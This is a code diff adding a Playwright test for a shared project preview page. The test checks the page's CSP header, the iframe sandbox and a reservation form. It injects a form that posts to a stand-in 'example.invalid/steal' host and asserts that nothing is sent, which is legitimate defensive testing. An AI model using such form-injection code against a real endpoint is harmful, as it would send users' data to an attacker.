@@ -90,6 +90,39 @@ for (const size of SIZES) {
     expect(page.url()).toBe(published.url);
     await page.screenshot({ path: `${SHOTS}/p03-publikovana-${size.width}.png` });
   });
+
+  test(`zdieľaná stránka ${size.width} px: submit formulára sa vykoná a nič sa neodošle`, async ({ page }) => {
+    await page.setViewportSize(size);
+    await signIn(page, 'share-' + size.width);
+    await createProject(page, 'Rezervácie');
+    await openPreview(page);
+    await page.click('#shareInstantBtn');
+    await expect(page.locator('#shareUrlInput')).toHaveValue(/\/p\/sh_[a-z0-9]{10}$/);
+    const url = await page.locator('#shareUrlInput').inputValue();
+
+    const response = await page.goto(url);
+    expect(response!.status()).toBe(200);
+    expect(response!.headers()['content-security-policy']).toContain("form-action 'none'");
+    await expect(page.locator('#client-preview-frame')).toHaveAttribute('sandbox', 'allow-scripts allow-forms');
+    const app = page.frameLocator('#client-preview-frame');
+    await app.getByRole('button', { name: 'Rezervovať' }).click();
+    await expect(app.getByRole('alert')).toHaveText('Zadaj meno.');
+    await reserve(app, 'Eva');
+    await expect(items(app)).toHaveText(['Eva']);
+
+    // Natívny formulár s cieľom musí ostať zablokovaný aj s allow-forms.
+    const requests: string[] = [];
+    page.on('request', r => requests.push(r.url()));
+    await app.locator('body').evaluate(body => {
+      const form = document.createElement('form');
+      form.action = 'https://example.invalid/steal'; form.method = 'post';
+      body.append(form); form.submit();
+    });
+    await page.waitForTimeout(300);
+    expect(requests).toEqual([]);
+    await expect(items(app)).toHaveText(['Eva']);
+    await page.screenshot({ path: `${SHOTS}/p03-zdielana-${size.width}.png` });
+  });
 }
 
 test('dva projekty si navzájom nevidia dáta', async ({ page }) => {
